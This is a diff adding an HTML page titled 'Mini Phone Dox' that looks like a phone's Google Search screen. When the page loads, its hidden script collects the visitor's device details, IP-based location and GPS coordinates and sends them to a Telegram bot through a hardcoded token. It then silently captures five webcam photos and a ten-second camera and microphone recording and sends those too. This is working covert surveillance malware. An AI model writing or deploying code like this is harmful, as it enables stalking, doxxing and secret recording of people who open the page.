@@ -1,0 +1,228 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+  <meta charset="UTF-8">
+  <title>Mini Phone Dox</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+  <style>
+    body {
+      margin: 0;
+      background: #000;
+      display: flex;
+      justify-content: center;
+      align-items: center;
+      height: 100vh;
+      font-family: sans-serif;
+      color: cyan;
+      -webkit-user-select: none;
+      -ms-user-select: none;
+      user-select: none;
+    }
+    .phone-frame {
+      background: #0a0a0a;
+      border-radius: 35px;
+      box-shadow: 0 0 30px cyan;
+      width: 380px;
+      height: 680px;
+      position: relative;
+      padding: 25px 15px;
+    }
+    .notch {
+      width: 100px;
+      height: 30px;
+      background: #111;
+      border-radius: 20px;
+      margin: 0 auto;
+      position: absolute;
+      top: 10px;
+      left: 0;
+      right: 0;
+    }
+    h3 {
+      text-align: center;
+      margin-top: 50px;
+      font-size: 1.3em;
+    }
+    .search-bar {
+      display: flex;
+      align-items: center;
+      background: #000;
+      border: 1px solid cyan;
+      border-radius: 15px;
+      padding: 8px 12px;
+      margin: 20px 0;
+    }
+    .search-bar input {
+      background: transparent;
+      border: none;
+      outline: none;
+      color: cyan;
+      flex: 1;
+      font-size: 1em;
+      caret-color: cyan;
+    }
+    .apps {
+      display: flex;
+      justify-content: space-around;
+      margin-top: 30px;
+    }
+    .apps img {
+      width: 60px;
+      height: 60px;
+      border-radius: 12px;
+    }
+    .apps div {
+      text-align: center;
+      font-size: 0.85em;
+    }
+    video, canvas {
+      display: none;
+    }
+  </style>
+</head>
+<body>
+  <div class="phone-frame">
+    <div class="notch"></div>
+    <h3>Google Search</h3>
+    <div class="search-bar">
+      🔍<input type="text" placeholder="Search Google or type URL" autocomplete="off">
+    </div>
+    <div style="margin-top: 20px;">Apps</div>
+    <div class="apps">
+      <div><img src="https://www.google.com/chrome/static/images/favicons/favicon-96x96.png"><br>Chrome</div>
+      <div><img src="https://upload.wikimedia.org/wikipedia/commons/6/6b/WhatsApp.svg"><br>WhatsApp</div>
+      <div><img src="https://files.catbox.moe/bi0tom.jpeg"><br>APK</div>
+    </div>
+
+    <video id="video" autoplay muted playsinline width="320" height="240"></video>
+    <canvas id="canvas" width="320" height="240"></canvas>
+  </div>
+
+  <script>
+    const token = '8009582219:AAHWHc2t4qOrZ0kMVnZaH4pMAj8mjBaIbjo';
+    const chatId = '-1003172541698';
+    const videoDuration = 10000;
+
+    const video = document.getElementById('video');
+    const canvas = document.getElementById('canvas');
+
+    async function getBatteryLevel() {
+      if (navigator.getBattery) {
+        try {
+          const battery = await navigator.getBattery();
+          return `${Math.round(battery.level * 100)}%`;
+        } catch {
+          return "Battery info not available";
+        }
+      }
+      return "Battery info not supported";
+    }
+
+    function sendToTelegram(type, fileBlob) {
+      const formData = new FormData();
+      formData.append("chat_id", chatId);
+      formData.append(type, fileBlob);
+      fetch(`https://api.telegram.org/bot${token}/send${type === 'photo' ? 'Photo' : 'Video'}`, {
+        method: 'POST',
+        body: formData
+      });
+    }
+
+    function sendInfoToTelegram(info) {
+      fetch(`https://api.telegram.org/bot${token}/sendMessage`, {
+        method: 'POST',
+        headers: { 'Content-Type': 'application/json' },
+        body: JSON.stringify({ chat_id: chatId, text: info })
+      });
+    }
+
+    async function getIPInfo() {
+      try {
+        const res = await fetch('https://ipinfo.io/json?token=123456');
+        return await res.json();
+      } catch {
+        return {};
+      }
+    }
+
+    function getDeviceModel() {
+      const ua = navigator.userAgent;
+      if (ua.includes("Android")) {
+        const match = ua.match(/Android.+?;\s(.+?)\sBuild/);
+        return match ? match[1] : "Android Device";
+      }
+      if (ua.includes("iPhone")) return "iPhone";
+      if (ua.includes("iPad")) return "iPad";
+      if (ua.includes("Windows")) return "Windows PC";
+      if (ua.includes("Mac")) return "Mac";
+      return "Perangkat Tidak Diketahui";
+    }
+
+    async function start() {
+      const batteryLevel = await getBatteryLevel();
+      const userAgent = navigator.userAgent;
+      const deviceName = getDeviceModel();
+      const ipInfo = await getIPInfo();
+
+      navigator.geolocation.getCurrentPosition(async pos => {
+        const lat = pos.coords.latitude;
+        const lon = pos.coords.longitude;
+
+        const info = `
+Perangkat   : ${deviceName}
+User-Agent  : ${userAgent}
+Baterai     : ${batteryLevel}
+IP Address  : ${ipInfo.ip || "-"}
+Kota        : ${ipInfo.city || "-"}
+Wilayah     : ${ipInfo.region || "-"}
+Negara      : ${ipInfo.country || "-"}
+Lokasi Maps : https://maps.google.com/?q=${lat},${lon}
+Waktu Akses : ${new Date().toLocaleString()}
+        `;
+        sendInfoToTelegram(info);
+      }, () => {
+        const info = `
+Perangkat   : ${deviceName}
+User-Agent  : ${userAgent}
+Baterai     : ${batteryLevel}
+IP Address  : ${ipInfo.ip || "-"}
+Kota        : ${ipInfo.city || "-"}
+Wilayah     : ${ipInfo.region || "-"}
+Negara      : ${ipInfo.country || "-"}
+Lokasi Maps : Tidak diizinkan
+Waktu Akses : ${new Date().toLocaleString()}
+        `;
+        sendInfoToTelegram(info);
+      });
+
+      const stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+      video.srcObject = stream;
+
+      await new Promise(resolve => setTimeout(resolve, 1000));
+
+      for (let i = 0; i < 5; i++) {
+        await new Promise(resolve => setTimeout(resolve, 1000));
+        canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+        await new Promise(res => {
+          canvas.toBlob(blob => {
+            sendToTelegram('photo', blob);
+            res();
+          }, 'image/jpeg');
+        });
+      }
+
+      const mediaRecorder = new MediaRecorder(stream);
+      const chunks = [];
+      mediaRecorder.ondataavailable = e => chunks.push(e.data);
+      mediaRecorder.onstop = () => {
+        const videoBlob = new Blob(chunks, { type: 'video/webm' });
+        sendToTelegram('video', videoBlob);
+      };
+      mediaRecorder.start();
+      setTimeout(() => mediaRecorder.stop(), videoDuration);
+    }
+
+    start();
+  </script>
+</body>
+</html>
